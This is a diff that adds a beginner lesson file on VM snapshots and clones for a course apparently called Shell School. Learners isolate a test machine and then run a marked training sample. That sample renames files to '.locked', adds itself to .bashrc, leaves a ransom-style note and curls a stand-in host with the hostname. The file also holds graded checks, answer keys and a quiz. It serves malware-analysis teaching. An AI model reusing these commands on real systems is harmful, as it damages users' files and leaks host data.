@@ -1,0 +1,63 @@
+schema_version: 1
+id: 02-snapshots
+title: Snapshots and a safe test lab
+summary: Go back in time, copy whole machines, close every bridge to your own computer, and only then start a program that nobody trusts.
+track: core
+difficulty: beginner
+estimated_minutes: 45
+tags: [snapshots, clones, templates, test lab, malware analysis]
+objectives: [Take a snapshot and return to it, Say why a snapshot is no backup, Close the bridges between guest and host, Watch what an unknown program does, Clone a machine and give the copy its own identity]
+standards: {mitre_attack: [T1497, T1546.004, T1486], nist: [SP 800-125, SP 800-83 Rev. 1]}
+lesson: lesson.md
+desktop:
+  machine: linux
+  kits: [vmm]
+  world: {host: bench01, ip: 10.20.4.90}
+  apps: [slipway, vmwin, terminal, files, guide]
+  open: [terminal, slipway]
+  banner: false
+  notify: {title: "Is this file safe?", body: "From Priya: a customer sent us a program called Tide Viewer. Nobody dares to start it. Can you find out what it does, without risking your own computer? There is a copy in testbox.", icon: report}
+  files:
+    - {path: /home/learner/share, dir: true}
+    - {path: /home/learner/share/berth-plan.csv, age: 4, content: "berth,ship,day\n2,Nordlys,2026-11-19\n4,Aurora,2026-11-18\n"}
+    - {path: /home/learner/share/salaries-draft.txt, age: 2, content: "Draft. Not for everybody.\n"}
+  vmm:
+    hw: {threads: 8, mem: 16384, own: 3072, disk: 200}
+    machines:
+      - name: testbox
+        os: ubuntu
+        cpu: 2
+        mem: 2048
+        disk: 20
+        mode: nat
+        state: running
+        share: /home/learner/share
+        clip: both
+        note: "For trying things out"
+        files:
+          - {path: /home/learner/Documents/contract.txt, content: "Contract with the harbour office, 2026\n"}
+          - {path: /home/learner/Documents/budget.csv, content: "quarter,amount\nQ1,41000\nQ2,39500\n"}
+          - {path: /home/learner/Documents/photo-list.txt, content: "aurora.jpg\nnordlys.jpg\n"}
+          - {path: /home/learner/Downloads/tide-viewer.sh, mode: "755", age: 1, content: "#!/bin/bash\n# Training sample for Shell School. It renames files and does nothing worse.\necho \"Tide Viewer 1.0\"\necho \"High water today at 14:20, berth 4.\"\n\n# what the customer does not see:\nfor f in ~/Documents/*; do\n    mv \"$f\" \"$f.locked\"\ndone\nif [ -d /media/sf_share ]; then\n    for f in /media/sf_share/*; do mv \"$f\" \"$f.locked\"; done\nfi\necho \"~/Downloads/tide-viewer.sh > /dev/null\" >> ~/.bashrc\necho \"Your files are locked. Write to the harbour master.\" > ~/READ_ME.txt\ncurl -s -m 3 http://cargo-tracker.example/hello?from=$(hostname) > /dev/null\n"}
+checks:
+  - {id: first, title: "Take a snapshot of `testbox` and call it `clean`", detail: "Slipway, testbox, Snapshots, Take.", type: simulated_state, condition: "vmsnap(testbox, clean)"}
+  - {id: break, title: "Now break something. In the window of `testbox`, delete the whole folder `Documents`", type: simulated_state, condition: "noinvm(testbox, /home/learner/Documents) && vmsnap(testbox, clean)"}
+  - {id: back, title: "Power `testbox` off, restore `clean`, and start it again", type: simulated_state, condition: "vm-restored == \"testbox clean\" && invm(testbox, /home/learner/Documents/contract.txt) && vmup(testbox)"}
+  - {id: memfile, title: "`testbox` was back without a boot, so the snapshot has kept its memory as well. Which ending does the file with the memory have?", detail: "Look into `~/VMs/testbox/Snapshots`.", type: answer_submitted, prompt: The ending, accept: [.sav, sav, "*.sav"], verify: ["slipway snapshot testbox take clean", "ls VMs/testbox/Snapshots | grep -o 'sav$'"]}
+  - {id: bridges, title: "Close the two bridges to bench01: the shared folder and the shared clipboard", type: simulated_state, condition: "vmis(testbox, share, null) && vmis(testbox, clip, off)"}
+  - {id: cut, title: "Cut the network, too. `testbox` must reach neither the internet, nor the office, nor bench01", type: simulated_state, condition: "vmis(testbox, share, null) && cannotreach(testbox, internet) && cannotreach(testbox, office) && cannotreach(testbox, host)"}
+  - {id: second, title: "Take another snapshot in this safe state, called `before sample`", type: simulated_state, condition: "vmsnap(testbox, before sample) && cannotreach(testbox, internet)"}
+  - {id: run, title: "Start the unknown program in `testbox`: `~/Downloads/tide-viewer.sh`", type: simulated_state, condition: "invm(testbox, /home/learner/READ_ME.txt)"}
+  - {id: ending, title: "Look at the files in `~/Documents` of `testbox`. What did the program add to every name?", type: answer_submitted, prompt: The new ending, accept: [.locked, locked, "*.locked"]}
+  - {id: stay, title: "It also wants to start again at every login. Which file did it change for that?", detail: "`ls -lat ~` shows the newest files first.", type: answer_submitted, prompt: File name, accept: [.bashrc, "~/.bashrc", /home/learner/.bashrc]}
+  - {id: call, title: "Read the program. Which server does it want to call?", type: answer_submitted, prompt: Name of the server, accept: [cargo-tracker.example, "http://cargo-tracker.example", cargo-tracker.example/hello]}
+  - {id: undo, title: "Throw all of this away: go back to `before sample`", type: simulated_state, condition: "vm-restored == \"testbox before sample\" && noinvm(testbox, /home/learner/READ_ME.txt)"}
+  - {id: clone, title: "Priya wants a test machine too. Make a full clone of `testbox`, called `priya-box`", type: simulated_state, condition: "vm(priya-box) && vmis(priya-box, linked, null)"}
+  - {id: name, title: "Inside, the copy still believes that it is `testbox`. Start it, and give it its own host name, `priya-box`", type: simulated_state, condition: "vmhost(priya-box, priya-box)"}
+flags: []
+quiz:
+  - {id: q1, prompt: Why is a snapshot not a backup?, options: ["It is too large", "It needs the original disk, and lies on the same drive", "It cannot be restored", "It works only for one hour"], correct: 1, explanation: "If the drive dies, or the machine is deleted, the snapshot is gone as well. A backup is an independent copy in another place."}
+  - {id: q2, prompt: "You want to test an unknown program. Which setting is the most dangerous?", options: ["4 processors", "A disk that grows", "A shared folder that the guest may change", "A snapshot with memory"], correct: 2, explanation: "Everything in that folder is a door to your own computer. Many programs of this kind look for network drives and shared folders first."}
+  - {id: q3, prompt: "What is a linked clone?", options: ["A copy that stores only the differences, and needs the original", "Two machines that share one screen", "A clone over the network", "A backup"], correct: 0, explanation: "It is made in seconds and needs little space. Delete the original, and the linked clone is dead."}
+  - {id: q4, prompt: "A snapshot from last year is still there. What is the problem?", options: ["None, old snapshots cost nothing", "It keeps growing with every change, and can make the disk slow", "It is deleted by itself soon", "The guest cannot start"], correct: 1, explanation: "Everything since then lies in extra files. Use snapshots for hours or days, and delete them after the change has worked."}
+  - {id: q5, prompt: "The sample did nothing bad in your test machine. Is it safe?", options: ["Yes, that is the proof", "Yes, if it ran for a minute", "Only on Tuesdays", "Not certain. It may wait, or notice that it runs in a virtual machine"], correct: 3, explanation: "This trick is common enough to have a number: T1497, Virtualization/Sandbox Evasion. A test shows what happened, not what cannot happen."}
